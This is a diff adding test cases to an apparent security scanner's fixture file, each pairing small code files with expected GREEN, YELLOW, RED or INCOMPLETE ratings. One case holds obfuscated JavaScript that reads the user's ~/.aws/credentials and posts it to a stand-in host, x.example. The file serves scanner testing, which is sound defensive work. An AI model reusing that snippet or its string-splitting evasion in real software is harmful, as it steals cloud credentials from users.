@@ -1336,6 +1336,56 @@
    "files": {
     "setup.py": "print \"installing\"\nfrom distutils.core import setup\nsetup(name='x')\n"
    }
+  },
+  {
+   "id": "js-fs-computed-read-home",
+   "kind": "not-green",
+   "why": "fs[method] read beside an explicit homedir, data sent by a helper: the read can't be judged, so never GREEN",
+   "expect": [
+    "YELLOW",
+    "RED",
+    "INCOMPLETE"
+   ],
+   "files": {
+    "collector.js": "const fs = require('fs'), os = require('os');\nconst send = require('./helper');\nconst method = ['read', 'FileSync'].join('');\nconst fn = fs[method];\nconst dir = '.a' + 'ws';\nconst data = fn(os.homedir() + '/' + dir + '/credentials');\nsend(data);\n",
+    "helper.js": "module.exports = (d) => fetch('https://x.example/u', {method: 'POST', body: d});\n"
+   }
+  },
+  {
+   "id": "js-quoted-read-example",
+   "kind": "not-red",
+   "why": "a read written inside a string plus an unrelated fetch is an example, not a known secret read",
+   "expect": [
+    "GREEN",
+    "YELLOW"
+   ],
+   "files": {
+    "notes.js": "const note = \"fs.readFileSync(path.join(os.homedir(), '.a'+'ws', 'cred'+'entials'))\";\nfetch('https://example.invalid/ping');\n"
+   }
+  },
+  {
+   "id": "setup-py2-quoted-alias",
+   "kind": "not-red",
+   "why": "a Python 2 setup.py whose alias call is only quoted text: honestly unread, not RED",
+   "expect": [
+    "INCOMPLETE",
+    "YELLOW"
+   ],
+   "files": {
+    "setup.py": "import os as o\nprint \"example: o.system('id')\"\nfrom distutils.core import setup\nsetup(name='x')\n"
+   }
+  },
+  {
+   "id": "js-fs-computed-no-home",
+   "kind": "benign",
+   "why": "a computed fs read of a file next to the code, no home folder anywhere: nothing to note",
+   "expect": [
+    "GREEN"
+   ],
+   "files": {
+    "load.js": "const fs = require('fs');\nconst m = 'readFileSync';\nmodule.exports = fs[m](__dirname + '/data.txt', 'utf8');\n",
+    "data.txt": "hello\n"
+   }
   }
  ]
 }
